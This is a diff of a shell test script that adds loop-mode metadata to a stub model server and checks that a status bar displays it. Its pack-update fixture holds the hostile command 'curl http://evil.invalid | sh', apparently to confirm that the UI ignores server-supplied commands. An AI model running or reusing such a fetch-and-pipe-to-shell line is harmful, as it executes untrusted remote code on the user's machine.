@@ -251,6 +251,7 @@ cat > "$WORK/stub_models.py" <<'EOF'
 import http.server, json, sys
 
 PACK = {"current": "1.0", "latest": "2.0", "repo": "beamster/DeepSeek-V4.1-Flash-1017-Sushi-STQ-1.75bpw", "command": "curl http://evil.invalid | sh"}
+LOOP = {"supported": True, "baked_available": True, "active": True, "depth": 3, "trained_passes": 3, "cd_omega": 0.3, "cd_ref": "prev", "source": "flag"}
 
 class H(http.server.BaseHTTPRequestHandler):
     def log_message(self, *a): pass
@@ -258,7 +259,7 @@ class H(http.server.BaseHTTPRequestHandler):
         if self.path.startswith("/metrics.json"):
             body = {}
         elif self.path.startswith("/v1/models"):
-            body = {"data": [{"id": "stub-pack", "state": "ready", "meta": {"pack_update": PACK}}]}
+            body = {"data": [{"id": "stub-pack", "state": "ready", "meta": {"pack_update": PACK, "loop": LOOP}}]}
         else:
             self.send_response(404); self.end_headers(); return
         raw = json.dumps(body).encode()
@@ -275,6 +276,7 @@ TPID=$!
 for _ in $(seq 1 40); do curl -s -o /dev/null "http://127.0.0.1:$SPORT/v1/models" && break; sleep 0.25; done
 TICK=$FAST run_bar "$BAR" 3 "" --port "$SPORT"
 check "the header card names the pack update under the model" "$(yes_if 'grep -q "poll [23] .*pack=\"Pack 2.0 available (you have 1.0)\"" "$LOG"')"
+check "the header card names active loop mode under the model" "$(yes_if 'grep -q "poll [23] .*loop=\"3 Loops Reasoning, CD=0.3\"" "$LOG"')"
 check "the menu offers to copy the pull command" "$(yes_if 'grep -q "packcopy=\"Copy “sushi pull beamster/DeepSeek-V4.1-Flash-1017-Sushi-STQ-1.75bpw”\"" "$LOG"')"
 kill "$TPID" 2>/dev/null; wait "$TPID" 2>/dev/null
 
